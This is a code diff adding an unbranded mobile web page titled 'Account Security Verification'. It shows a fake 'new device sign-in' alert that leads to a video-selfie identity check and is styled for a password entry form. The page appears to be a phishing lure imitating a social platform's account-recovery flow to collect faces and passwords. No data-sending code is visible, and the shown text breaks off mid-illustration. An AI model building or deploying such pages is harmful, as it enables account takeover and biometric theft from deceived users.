@@ -1,1 +1,2323 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, viewport-fit=cover" />
+  <title>Account Security Verification</title>
+  <style>
+    :root {
+      --bg-page: #000000;
+      --bg-elevated: #111315;
+      --bg-field: #16181a;
+      --border-line: #26292e;
+      --border-focus: #3b82f6;
+      --text-primary: #f5f7fa;
+      --text-secondary: #c7cdd6;
+      --text-muted: #8b929e;
+      --accent-blue: #2563eb;
+      --accent-blue-hover: #1d4ed8;
+      --accent-link: #4b8df8;
+      --warn-red: #ef4444;
+      --radius-pill: 999px;
+      --radius-input: 12px;
+      --radius-banner: 16px;
+    }
+
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+      -webkit-tap-highlight-color: transparent;
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+    }
+
+    html,
+    body {
+      width: 100%;
+      min-height: 100%;
+      overflow-x: hidden;
+      background-color: var(--bg-page);
+      color: var(--text-primary);
+      -webkit-font-smoothing: antialiased;
+      -moz-osx-font-smoothing: grayscale;
+    }
+
+    .app-screen {
+      width: 100%;
+      min-height: 100vh;
+      min-height: 100dvh;
+      max-width: 540px;
+      margin: 0 auto;
+      background-color: var(--bg-page);
+      display: flex;
+      flex-direction: column;
+      padding: 14px 18px 22px;
+      padding-top: calc(14px + env(safe-area-inset-top));
+      padding-bottom: calc(22px + env(safe-area-inset-bottom));
+      position: relative;
+    }
+
+    @media (min-width: 768px) {
+      body {
+        background-color: #050608;
+      }
+
+      .app-screen {
+        max-width: 560px;
+        margin: 20px auto;
+        min-height: calc(100dvh - 40px);
+        border: 1px solid #1b1e23;
+        border-radius: 24px;
+        padding: 20px 26px 26px;
+        box-shadow: 0 20px 60px rgba(0, 0, 0, 0.65);
+      }
+    }
+
+    @media (max-width: 380px) {
+      .app-screen {
+        padding-left: 14px;
+        padding-right: 14px;
+      }
+
+      .screen-title {
+        font-size: 21px;
+      }
+
+      .ring-frame {
+        width: 248px;
+        height: 248px;
+      }
+
+      .lens-mask {
+        width: 214px;
+        height: 214px;
+      }
+    }
+
+    .view {
+      display: none;
+      flex: 1 0 auto;
+      width: 100%;
+      flex-direction: column;
+      animation: fadeIn 0.16s ease-out;
+    }
+
+    .view.active {
+      display: flex;
+    }
+
+    @keyframes fadeIn {
+      from { opacity: 0; }
+      to { opacity: 1; }
+    }
+
+    .top-bar {
+      width: 100%;
+      min-height: 44px;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      margin-bottom: 10px;
+      flex-shrink: 0;
+    }
+
+    .back-circle-btn {
+      width: 38px;
+      height: 38px;
+      border-radius: 50%;
+      border: none;
+      background: rgba(255, 255, 255, 0.06);
+      color: var(--text-primary);
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      cursor: pointer;
+      transition: background-color 0.15s ease;
+    }
+
+    .back-circle-btn:hover {
+      background: rgba(255, 255, 255, 0.12);
+    }
+
+    .top-title {
+      font-size: 16px;
+      font-weight: 700;
+      color: var(--text-primary);
+      letter-spacing: -0.2px;
+    }
+
+    .help-top-btn {
+      border: none;
+      background: transparent;
+      color: var(--text-primary);
+      font-size: 15px;
+      font-weight: 500;
+      padding: 6px 10px;
+      border-radius: 8px;
+      cursor: pointer;
+    }
+
+    .help-top-btn:hover {
+      background: rgba(255, 255, 255, 0.08);
+    }
+
+    .screen-title {
+      width: 100%;
+      font-size: clamp(22px, 5vw, 25px);
+      font-weight: 700;
+      line-height: 1.24;
+      letter-spacing: -0.3px;
+      color: var(--text-primary);
+      margin-bottom: 10px;
+    }
+
+    .screen-subtitle {
+      width: 100%;
+      font-size: clamp(13.5px, 3.6vw, 14.5px);
+      font-weight: 400;
+      line-height: 1.52;
+      color: var(--text-secondary);
+      margin-bottom: 18px;
+    }
+
+    .highlight-blue {
+      color: var(--accent-link);
+      font-weight: 600;
+    }
+
+    .bottom-cta {
+      width: 100%;
+      margin-top: auto;
+      padding-top: 24px;
+      display: flex;
+      flex-direction: column;
+      gap: 8px;
+    }
+
+    .btn-primary-full {
+      width: 100%;
+      height: 46px;
+      border: none;
+      border-radius: var(--radius-pill);
+      background-color: var(--accent-blue);
+      color: #ffffff;
+      font-size: 15px;
+      font-weight: 600;
+      cursor: pointer;
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      gap: 8px;
+      transition: background-color 0.15s ease, opacity 0.15s ease;
+    }
+
+    .btn-primary-full:hover:not(:disabled) {
+      background-color: var(--accent-blue-hover);
+    }
+
+    .btn-primary-full:disabled {
+      background-color: #26292e;
+      color: #8b929e;
+      cursor: not-allowed;
+    }
+
+    .btn-secondary-text {
+      width: 100%;
+      height: 40px;
+      border: none;
+      border-radius: var(--radius-pill);
+      background: transparent;
+      color: var(--accent-link);
+      font-size: 14px;
+      font-weight: 600;
+      cursor: pointer;
+    }
+
+    .btn-secondary-text:hover {
+      background: rgba(75, 141, 248, 0.08);
+    }
+
+    .alert-center {
+      width: 100%;
+      margin-top: clamp(32px, 9vh, 72px);
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      text-align: center;
+    }
+
+    .warn-icon-circle {
+      width: 60px;
+      height: 60px;
+      border-radius: 50%;
+      background-color: #1f2227;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      margin-bottom: 22px;
+    }
+
+    .alert-center .screen-title {
+      max-width: 350px;
+      margin-bottom: 12px;
+    }
+
+    .alert-center .screen-subtitle {
+      max-width: 350px;
+      margin-bottom: 14px;
+    }
+
+    .alert-note-muted {
+      max-width: 330px;
+      font-size: 13px;
+      line-height: 1.48;
+      color: var(--text-muted);
+    }
+
+    .dismiss-box {
+      display: none;
+      width: 100%;
+      max-width: 360px;
+      margin-top: 16px;
+      padding: 11px 14px;
+      border-radius: 12px;
+      background: var(--bg-elevated);
+      border: 1px solid var(--border-line);
+      font-size: 13px;
+      color: var(--text-secondary);
+    }
+
+    .dismiss-box.open {
+      display: block;
+    }
+
+    .method-card {
+      width: 100%;
+      padding: 16px;
+      border-radius: 14px;
+      background-color: var(--bg-elevated);
+      border: 1px solid #2e343d;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 12px;
+    }
+
+    .method-title {
+      font-size: 15px;
+      font-weight: 700;
+      color: var(--text-primary);
+      margin-bottom: 3px;
+    }
+
+    .method-sub {
+      font-size: 13px;
+      color: var(--text-muted);
+    }
+
+    .radio-dot {
+      width: 20px;
+      height: 20px;
+      border-radius: 50%;
+      border: 2px solid var(--accent-link);
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      flex-shrink: 0;
+    }
+
+    .radio-dot::after {
+      content: "";
+      width: 10px;
+      height: 10px;
+      border-radius: 50%;
+      background-color: var(--accent-link);
+    }
+
+    .hero-graphic-wrap {
+      width: 100%;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      margin: 4px 0 18px;
+    }
+
+    .hero-graphic-wrap svg {
+      display: block;
+      width: 100%;
+      max-width: 310px;
+      height: auto;
+    }
+
+    .points-stack {
+      width: 100%;
+      display: flex;
+      flex-direction: column;
+      gap: 18px;
+      margin-top: 6px;
+    }
+
+    .point-item {
+      width: 100%;
+      display: flex;
+      align-items: flex-start;
+      gap: 14px;
+      font-size: 14px;
+      line-height: 1.5;
+      color: var(--text-secondary);
+    }
+
+    .point-item svg {
+      flex-shrink: 0;
+      margin-top: 2px;
+      color: var(--text-primary);
+    }
+
+    .inline-link-btn {
+      background: none;
+      border: none;
+      color: var(--accent-link);
+      font-size: 14px;
+      font-weight: 600;
+      cursor: pointer;
+      display: inline;
+      padding: 0;
+    }
+
+    .inline-drawer {
+      display: none;
+      margin-top: 8px;
+      padding: 10px 12px;
+      border-radius: 10px;
+      background: var(--bg-elevated);
+      border: 1px solid var(--border-line);
+      font-size: 12.5px;
+      line-height: 1.45;
+      color: var(--text-secondary);
+    }
+
+    .inline-drawer.open {
+      display: block;
+    }
+
+    .selfie-banner {
+      width: 100%;
+      border-radius: var(--radius-banner);
+      overflow: hidden;
+      margin: 4px 0 22px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+    }
+
+    .selfie-banner svg {
+      display: block;
+      width: 100%;
+      height: auto;
+      max-height: 210px;
+    }
+
+    .tips-heading {
+      font-size: 15.5px;
+      font-weight: 700;
+      color: var(--text-primary);
+      margin-bottom: 14px;
+    }
+
+    .tips-list {
+      width: 100%;
+      display: flex;
+      flex-direction: column;
+      gap: 14px;
+    }
+
+    .tip-row {
+      display: flex;
+      align-items: center;
+      gap: 14px;
+      font-size: 14.5px;
+      line-height: 1.42;
+      color: var(--text-secondary);
+    }
+
+    .tip-check {
+      color: var(--text-primary);
+      font-size: 15px;
+      font-weight: 700;
+      flex-shrink: 0;
+    }
+
+    .capture-area {
+      width: 100%;
+      flex: 1;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: flex-start;
+      padding-top: 20px;
+      text-align: center;
+    }
+
+    .ring-frame {
+      position: relative;
+      width: 286px;
+      height: 286px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      margin-bottom: 28px;
+      flex-shrink: 0;
+    }
+
+    .ring-frame.angle-pulse {
+      animation: ringPulse 0.5s ease;
+    }
+
+    .ring-frame.wrong-shake {
+      animation: wrongShake 0.5s ease;
+    }
+
+    @keyframes ringPulse {
+      0% { transform: scale(1); }
+      45% { transform: scale(1.03); }
+      100% { transform: scale(1); }
+    }
+
+    @keyframes wrongShake {
+      0%, 100% { transform: translateX(0); }
+      20% { transform: translateX(-9px); }
+      40% { transform: translateX(9px); }
+      60% { transform: translateX(-6px); }
+      80% { transform: translateX(6px); }
+    }
+
+    .ring-svg {
+      position: absolute;
+      inset: 0;
+      width: 100%;
+      height: 100%;
+      transform: rotate(-90deg);
+      pointer-events: none;
+    }
+
+    #progress-ring {
+      transition: stroke-dashoffset 0.35s ease, stroke 0.2s ease;
+    }
+
+    .ring-frame.angle-pulse #progress-ring {
+      stroke: #38bdf8;
+    }
+
+    .ring-frame.wrong-shake #progress-ring {
+      stroke: var(--warn-red);
+    }
+
+    .lens-mask {
+      width: 248px;
+      height: 248px;
+      border-radius: 50%;
+      background-color: var(--bg-elevated);
+      overflow: hidden;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      border: 1px solid var(--border-line);
+    }
+
+    .lens-mask video {
+      width: 100%;
+      height: 100%;
+      object-fit: cover;
+      transform: scaleX(-1);
+    }
+
+    .lens-fallback {
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      gap: 8px;
+      padding: 14px;
+      font-size: 13px;
+      color: var(--text-muted);
+    }
+
+    .cue-pointer {
+      position: absolute;
+      left: 50%;
+      top: -22px;
+      transform: translateX(-50%);
+      width: 46px;
+      height: 46px;
+      border-radius: 50%;
+      background-color: var(--accent-blue);
+      color: #ffffff;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      box-shadow: 0 4px 14px rgba(37, 99, 235, 0.35);
+      transition: left 0.25s ease, top 0.25s ease, transform 0.25s ease, background-color 0.2s ease;
+      z-index: 5;
+    }
+
+    .cue-pointer.left {
+      left: -22px;
+      top: 50%;
+      transform: translateY(-50%);
+    }
+
+    .cue-pointer.right {
+      left: calc(100% - 24px);
+      top: 50%;
+      transform: translateY(-50%);
+    }
+
+    .cue-pointer.top {
+      left: 50%;
+      top: -22px;
+      transform: translateX(-50%);
+    }
+
+    .cue-pointer.cue-alert {
+      background-color: #0284c7;
+    }
+
+    .cue-pointer.cue-wrong {
+      background-color: var(--warn-red);
+    }
+
+    .capture-prompt {
+      font-size: 21px;
+      font-weight: 700;
+      color: var(--text-primary);
+      margin-bottom: 6px;
+    }
+
+    .capture-prompt.error-text {
+      color: var(--warn-red);
+    }
+
+    .capture-sub {
+      font-size: 13.5px;
+      color: var(--text-muted);
+    }
+
+    .reload-screen {
+      display: none;
+      position: fixed;
+      inset: 0;
+      background-color: rgba(0, 0, 0, 0.96);
+      z-index: 30;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      text-align: center;
+      padding: 24px;
+    }
+
+    .reload-screen.open {
+      display: flex;
+    }
+
+    .spinner-lg {
+      width: 42px;
+      height: 42px;
+      border: 3px solid rgba(255, 255, 255, 0.16);
+      border-top-color: var(--accent-blue);
+      border-radius: 50%;
+      animation: spinAnim 0.8s linear infinite;
+      margin-bottom: 16px;
+    }
+
+    @keyframes spinAnim {
+      to { transform: rotate(360deg); }
+    }
+
+    .reload-title {
+      font-size: 18px;
+      font-weight: 700;
+      color: var(--text-primary);
+      margin-bottom: 5px;
+    }
+
+    .reload-sub {
+      font-size: 13px;
+      color: var(--text-muted);
+    }
+
+    .security-lang-row {
+      width: 100%;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      padding: 2px 0 8px;
+      margin-bottom: 6px;
+      position: relative;
+      z-index: 20;
+    }
+
+    .lang-pill-btn {
+      display: inline-flex;
+      align-items: center;
+      gap: 6px;
+      background-color: var(--bg-elevated);
+      color: var(--text-secondary);
+      border: 1px solid var(--border-line);
+      border-radius: var(--radius-pill);
+      padding: 6px 12px;
+      font-size: 12.5px;
+      font-weight: 500;
+      cursor: pointer;
+      transition: background-color 0.15s ease, border-color 0.15s ease;
+    }
+
+    .lang-pill-btn:hover {
+      background-color: #181b1f;
+      border-color: #363b44;
+      color: var(--text-primary);
+    }
+
+    .lang-backdrop {
+      display: none;
+      position: fixed;
+      inset: 0;
+      background: rgba(0, 0, 0, 0.72);
+      z-index: 50;
+      align-items: center;
+      justify-content: center;
+      padding: 18px;
+    }
+
+    .lang-backdrop.open {
+      display: flex;
+    }
+
+    .lang-dialog {
+      width: 100%;
+      max-width: 380px;
+      max-height: 76dvh;
+      background-color: #14171a;
+      border: 1px solid #282c32;
+      border-radius: 18px;
+      overflow: hidden;
+      display: flex;
+      flex-direction: column;
+      box-shadow: 0 18px 48px rgba(0, 0, 0, 0.75);
+    }
+
+    .lang-dialog-header {
+      padding: 14px 16px;
+      border-bottom: 1px solid #23272d;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      font-size: 15px;
+      font-weight: 700;
+      color: var(--text-primary);
+    }
+
+    .lang-close-btn {
+      width: 30px;
+      height: 30px;
+      border-radius: 50%;
+      border: none;
+      background: rgba(255, 255, 255, 0.06);
+      color: var(--text-secondary);
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      cursor: pointer;
+    }
+
+    .lang-close-btn:hover {
+      background: rgba(255, 255, 255, 0.12);
+      color: var(--text-primary);
+    }
+
+    .lang-list {
+      overflow-y: auto;
+      display: flex;
+      flex-direction: column;
+    }
+
+    .lang-option-btn {
+      width: 100%;
+      padding: 13px 16px;
+      background: transparent;
+      border: none;
+      border-bottom: 1px solid rgba(255, 255, 255, 0.05);
+      color: var(--text-primary);
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 12px;
+      font-size: 14.5px;
+      cursor: pointer;
+      text-align: left;
+      transition: background-color 0.12s ease;
+    }
+
+    .lang-option-btn:last-child {
+      border-bottom: none;
+    }
+
+    .lang-option-btn:hover {
+      background-color: rgba(255, 255, 255, 0.05);
+    }
+
+    .lang-option-sub {
+      display: block;
+      font-size: 11.5px;
+      color: var(--text-muted);
+      margin-top: 2px;
+    }
+
+    .lang-radio {
+      width: 19px;
+      height: 19px;
+      border-radius: 50%;
+      border: 2px solid #525864;
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      flex-shrink: 0;
+    }
+
+    .lang-option-btn.selected .lang-radio {
+      border-color: var(--accent-link);
+    }
+
+    .lang-option-btn.selected .lang-radio::after {
+      content: "";
+      width: 9px;
+      height: 9px;
+      border-radius: 50%;
+      background-color: var(--accent-link);
+    }
+
+    .password-box {
+      width: 100%;
+      flex: 1;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      padding: 12px 2px;
+      text-align: center;
+    }
+
+    .lock-badge {
+      width: 64px;
+      height: 64px;
+      border-radius: 50%;
+      background-color: var(--bg-elevated);
+      border: 1px solid var(--border-line);
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      margin-bottom: 20px;
+      color: var(--accent-link);
+    }
+
+    .pass-heading {
+      font-size: clamp(20px, 4.8vw, 23px);
+      font-weight: 700;
+      color: var(--text-primary);
+      margin-bottom: 8px;
+    }
+
+    .pass-sub {
+      max-width: 340px;
+      font-size: 13.5px;
+      line-height: 1.52;
+      color: var(--text-muted);
+      margin-bottom: 22px;
+    }
+
+    #password-form {
+      width: 100%;
+      max-width: 420px;
+      display: flex;
+      flex-direction: column;
+    }
+
+    .field-group {
+      width: 100%;
+      margin-bottom: 16px;
+      text-align: left;
+    }
+
+    [dir="rtl"] .field-group {
+      text-align: right;
+    }
+
+    .field-label {
+      display: block;
+      font-size: 13px;
+      font-weight: 600;
+      color: var(--text-secondary);
+      margin-bottom: 7px;
+    }
+
+    .input-wrap {
+      position: relative;
+      width: 100%;
+      display: flex;
+      align-items: center;
+    }
+
+    .pass-input {
+      width: 100%;
+      height: 46px;
+      padding: 0 44px 0 14px;
+      border-radius: var(--radius-input);
+      border: 1px solid var(--border-line);
+      background-color: var(--bg-field);
+      color: var(--text-primary);
+      font-size: 15px;
+      outline: none;
+      transition: border-color 0.15s ease;
+    }
+
+    .pass-input:focus {
+      border-color: var(--border-focus);
+    }
+
+    .eye-toggle {
+      position: absolute;
+      right: 6px;
+      width: 34px;
+      height: 34px;
+      border: none;
+      border-radius: 50%;
+      background: transparent;
+      color: var(--text-muted);
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      cursor: pointer;
+    }
+
+    .eye-toggle:hover {
+      color: var(--text-primary);
+    }
+
+    .forgot-wrap {
+      margin-top: 12px;
+    }
+
+    .forgot-btn {
+      background: none;
+      border: none;
+      color: var(--accent-link);
+      font-size: 13.5px;
+      font-weight: 600;
+      cursor: pointer;
+    }
+
+    .forgot-btn:hover {
+      text-decoration: underline;
+    }
+
+    .status-note {
+      display: none;
+      max-width: 420px;
+      width: 100%;
+      margin-top: 12px;
+      padding: 10px 12px;
+      border-radius: 10px;
+      background: var(--bg-elevated);
+      border: 1px solid var(--border-line);
+      font-size: 12.5px;
+      color: var(--text-secondary);
+    }
+
+    .status-note.open {
+      display: block;
+    }
+
+    .footer-meta {
+      width: 100%;
+      margin-top: auto;
+      padding-top: 18px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      font-size: 12.5px;
+      color: var(--text-muted);
+    }
+
+    .footer-help-btn {
+      background: none;
+      border: none;
+      color: var(--text-muted);
+      font-size: 12.5px;
+      font-weight: 500;
+      cursor: pointer;
+    }
+
+    .footer-help-btn:hover {
+      color: var(--text-primary);
+    }
+
+    .mini-spinner {
+      width: 15px;
+      height: 15px;
+      border: 2px solid rgba(255, 255, 255, 0.3);
+      border-top-color: #ffffff;
+      border-radius: 50%;
+      animation: spinAnim 0.75s linear infinite;
+    }
+
+    .sheet-backdrop {
+      display: none;
+      position: fixed;
+      inset: 0;
+      background: rgba(0, 0, 0, 0.65);
+      z-index: 45;
+      justify-content: center;
+      align-items: flex-end;
+    }
+
+    .sheet-backdrop.open {
+      display: flex;
+    }
+
+    .sheet-panel {
+      width: 100%;
+      max-width: 540px;
+      max-height: 65vh;
+      background-color: var(--bg-elevated);
+      border-top: 1px solid var(--border-line);
+      border-radius: 20px 20px 0 0;
+      padding: 10px 20px 24px;
+      overflow-y: auto;
+    }
+
+    .sheet-grab {
+      width: 36px;
+      height: 4px;
+      border-radius: 999px;
+      background: #3b4048;
+      margin: 0 auto 12px;
+      cursor: pointer;
+    }
+
+    .sheet-heading {
+      font-size: 16px;
+      font-weight: 700;
+      text-align: center;
+      padding-bottom: 12px;
+      border-bottom: 1px solid var(--border-line);
+      margin-bottom: 14px;
+    }
+
+    .sheet-copy {
+      font-size: 13.5px;
+      line-height: 1.5;
+      color: var(--text-secondary);
+      margin-bottom: 14px;
+    }
+
+    .sheet-tip {
+      margin-bottom: 12px;
+    }
+
+    .sheet-tip-title {
+      font-size: 14px;
+      font-weight: 700;
+      color: var(--text-primary);
+      margin-bottom: 2px;
+    }
+
+    .sheet-tip-desc {
+      font-size: 13px;
+      line-height: 1.45;
+      color: var(--text-muted);
+    }
+
+    .sheet-actions {
+      display: flex;
+      gap: 8px;
+      margin-top: 16px;
+      padding-top: 12px;
+      border-top: 1px solid var(--border-line);
+    }
+
+    .sheet-btn {
+      flex: 1;
+      height: 36px;
+      border-radius: var(--radius-pill);
+      border: 1px solid var(--border-line);
+      background-color: var(--bg-field);
+      color: var(--text-secondary);
+      font-size: 12.5px;
+      font-weight: 500;
+      cursor: pointer;
+    }
+  </style>
+</head>
+<body>
+  <div class="app-screen">
+    <section class="view active" id="view-1">
+      <div class="alert-center">
+        <div class="warn-icon-circle" aria-hidden="true">
+          <svg width="24" height="24" viewBox="0 0 24 24" fill="#f5f7fa">
+            <path d="M12 3.2L21.5 19.6C21.8 20.1 21.4 20.8 20.8 20.8H3.2C2.6 20.8 2.2 20.1 2.5 19.6L12 3.2Z"></path>
+            <rect x="11.1" y="9.2" width="1.8" height="5.6" rx="0.9" fill="#1f2227"></rect>
+            <circle cx="12" cy="17.2" r="1.1" fill="#1f2227"></circle>
+          </svg>
+        </div>
+        <h1 class="screen-title" id="v1-title">Did you sign in on a new device?</h1>
+        <p class="screen-subtitle" id="v1-lead">
+          Someone recently signed in to your account from a new device. If this wasn't you, we can help you secure your account immediately.
+        </p>
+        <p class="alert-note-muted" id="v1-sub">
+          If this was you, you can ignore and close this message.
+        </p>
+
+        <div class="dismiss-box" id="dismiss-box">
+          Alert closed. Tap <strong>No, this wasn't me</strong> anytime to check your account security.
+        </div>
+      </div>
+      <div class="bottom-cta">
+        <button type="button" class="btn-primary-full" id="v1-btn-primary" onclick="openView(2)">No, this wasn't me</button>
+        <button type="button" class="btn-secondary-text" id="v1-btn-ignore" onclick="dismissAlert()">Ignore</button>
+      </div>
+    </section>
+
+    <section class="view" id="view-2">
+      <div class="top-bar">
+        <button type="button" class="back-circle-btn" onclick="openView(1)" aria-label="Close">
+          <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round">
+            <line x1="18" y1="6" x2="6" y2="18"></line>
+            <line x1="6" y1="6" x2="18" y2="18"></line>
+          </svg>
+        </button>
+      </div>
+      <h2 class="screen-title">Choose a way to confirm it's you</h2>
+      <p class="screen-subtitle">
+        Select the verification option below to confirm your account after the new device sign-in.
+      </p>
+      <div class="method-card">
+        <div>
+          <div class="method-title">Take a video selfie</div>
+          <div class="method-sub">Complete a quick guided capture in good lighting.</div>
+        </div>
+        <div class="radio-dot"></div>
+      </div>
+      <div class="bottom-cta">
+        <button type="button" class="btn-primary-full" onclick="openView(3)">Continue</button>
+      </div>
+    </section>
+
+    <section class="view" id="view-3">
+      <div class="top-bar">
+        <button type="button" class="back-circle-btn" onclick="openView(2)" aria-label="Back">
+          <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round">
+            <line x1="19" y1="12" x2="5" y2="12"></line>
+            <polyline points="12 19 5 12 12 5"></polyline>
+          </svg>
+        </button>
+      </div>
+
+      <div class="hero-graphic-wrap">
+        <svg xmlns="http://www.w3.org/2000/svg"
+             viewBox="0 0 580 340"
+             width="100%"
+             role="img"
+             aria-label="Identity verification illustration">
+          <defs>
+            <linearGradient id="id-blue" x1="0" y1="0" x2="1" y2="1">
+              <stop offset="0%" stop-color="#1685F5"/>
+              <stop offset="100%" stop-color="#0754C9"/>
+            </linearGradient>
+            <linearGradient id="id-bg" x1="0" y1="0" x2="1" y2="1">
+              <stop offset="0%" stop-color="#FCE5F5"/>
+              <stop offset="100%" stop-color="#D4D5FF"/>
+            </linearGradient>
+            <linearGradient id="id-shirt" x1="0" y1="0" x2="1" y2="1">
+              <stop offset="0%" stop-color="#D9429C"/>
+              <stop offset="100%" stop-color="#8452DD"/>
+            </linearGradient>
+            <filter id="id-shadow" x="-20%" y="-20%" width="140%" height="140%">
+              <feDropShadow dx="0" dy="4" stdDeviation="5" flood-color="#000" flood-opacity=".18"/>
+            </filter>
+            <clipPath id="id-avatarClip">
+              <circle cx="130" cy="170" r="66"/>
+            </clipPath>
+          </defs>
+          <circle cx="295" cy="166" r="101" fill="url(#id-blue)" filter="url(#id-shadow)"/>
+          <path d="M236 166 L277 207 L359 119" fill="none" stroke="#FFFFFF" stroke-width="17" stroke-linecap="round" stroke-linejoin="round"/>
+          <circle cx="130" cy="170" r="73" fill="#FFFFFF" filter="url(#id-shadow)"/>
+          <g clip-path="url(#id-avatarClip)">
+            <rect x="60" y="100" width="140" height="140" fill="url(#id-bg)"/>
+            <path d="M84 156 Q80 96 132 96 Q182 96 183 158 L178 222 L84 222Z" fill="#8A2A2C"/>
+            <path d="M120 172 L119 208 L149 208 L146 168Z" fill="#DC8E70"/>
+            <path d="M60 248 Q68 210 113 200 L133 194 L157 200 Q191 210 200 248Z" fill="url(#id-shirt)"/>
+            <path d="M101 134 Q106 111 135 111 Q166 111 166 145 L161 177 Q154 198 133 200 Q111 196 100 175Z" fill="#EBA284"/>
+            <path d="M97 148 Q95 113 125 103 Q159 95 172 126 L167 144 Q147 131 133 119 Q119 135 102 146Z" fill="#962C2E"/>
+            <path d="M111 142 Q118 139 125 142" fill="none" stroke="#5A2722" stroke-width="2.4" stroke-linecap="round"/>
+            <path d="M144 141 Q151 138 158 141" fill="none" stroke="#5A2722" stroke-width="2.4" stroke-linecap="round"/>
+            <ellipse cx="118" cy="152" rx="3.8" ry="4.4" fill="#231F20"/>
+            <ellipse cx="151" cy="151" rx="3.8" ry="4.4" fill="#231F20"/>
+            <path d="M135 155 L132 170 L138 172" fill="none" stroke="#C07960" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"/>
+            <path d="M124 182 Q135 189 146 181" fill="none" stroke="#A54F45" stroke-width="2.8" stroke-linecap="round"/>
+          </g>
+          <g filter="url(#id-shadow)">
+            <rect x="407" y="48" width="91" height="146" rx="13" fill="#FFFFFF"/>
+            <rect x="413" y="54" width="79" height="134" rx="9" fill="url(#id-bg)"/>
+            <circle cx="452" cy="83" r="18" fill="#EBA284"/>
+            <path d="M434 82 Q434 58 453 59 Q474 60 470 85 Q462 73 452 68 Q444 78 434 82Z" fill="#962C2E"/>
+            <circle cx="447" cy="83" r="1.7" fill="#231F20"/>
+            <circle cx="458" cy="83" r="1.7" fill="#231F20"/>
+            <path d="M448 90 Q452.5 93.5 457 90" fill="none" stroke="#A54F45" stroke-width="2" stroke-linecap="round"/>
+            <path d="M423 144 Q426 110 451 108 Q477 110 480 144 L480 186 L423 186Z" fill="#F0B59D"/>
+            <path d="M440 108 L451 120 L462 108" fill="#FFFFFF"/>
+            <rect x="438" y="138" width="27" height="16" rx="4" fill="#8654D8"/>
+          </g>
+          <g filter="url(#id-shadow)">
+            <rect x="375" y="184" width="166" height="102" rx="12" fill="#FFFFFF"/>
+            <rect x="387" y="196" width="53" height="66" rx="7" fill="url(#id-bg)"/>
+            <circle cx="413" cy="216" r="11.5" fill="#EBA284"/>
+            <path d="M401 215 Q401 200 414 202 Q425 203 424 216 L419 210 Q411 208 406 215Z" fill="#962C2E"/>
+            <circle cx="410" cy="216" r="1.3" fill="#231F20"/>
+            <circle cx="417" cy="216" r="1.3" fill="#231F20"/>
+            <path d="M410.5 221.5 Q413.5 223.5 416.5 221.5" fill="none" stroke="#A54F45" stroke-width="1.6" stroke-linecap="round"/>
+            <path d="M393 254 Q395 235 413 233 Q431 235 434 254Z" fill="url(#id-shirt)"/>
+            <rect x="449" y="201" width="76" height="7" rx="3.5" fill="#A5BDFA"/>
+            <rect x="449" y="216" width="59" height="6" rx="3" fill="#B8C9FA"/>
+            <rect x="449" y="230" width="68" height="6" rx="3" fill="#B8C9FA"/>
+            <rect x="449" y="247" width="24" height="6" rx="3" fill="#A5BDFA"/>
+            <rect x="481" y="247" width="24" height="6" rx="3" fill="#A5BDFA"/>
+          </g>
+        </svg>
+      </div>
+
+      <h2 class="screen-title">Confirm your identity with a video selfie</h2>
+
+      <div class="points-stack">
+        <div class="point-item">
+          <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+            <circle cx="12" cy="12" r="10"></circle>
+            <circle cx="9" cy="10" r="1.2" fill="currentColor"></circle>
+            <circle cx="15" cy="10" r="1.2" fill="currentColor"></circle>
+            <path d="M8.5 14.5C9.5 16 10.7 16.5 12 16.5C13.3 16.5 14.5 16 15.5 14.5"></path>
+          </svg>
+          <div>
+            <span>We'll compare your selfie to photos on your profile and your verification selfie, if you have one, using facial recognition technology. </span>
+            <button type="button" class="inline-link-btn" onclick="toggleInline('inline-drawer-3')">Learn how we use this technology.</button>
+            <div class="inline-drawer" id="inline-drawer-3">
+              On-screen head movement steps verify real-time liveness during this session before account confirmation.
+            </div>
+          </div>
+        </div>
+
+        <div class="point-item">
+          <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+            <rect x="4" y="11" width="16" height="10" rx="2"></rect>
+            <path d="M8 11V7a4 4 0 0 1 8 0v4"></path>
+          </svg>
+          <span>Your selfie will be used to confirm your identity and to <span class="highlight-blue">keep our community safe.</span></span>
+        </div>
+
+        <div class="point-item">
+          <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+            <polyline points="3 6 5 6 21 6"></polyline>
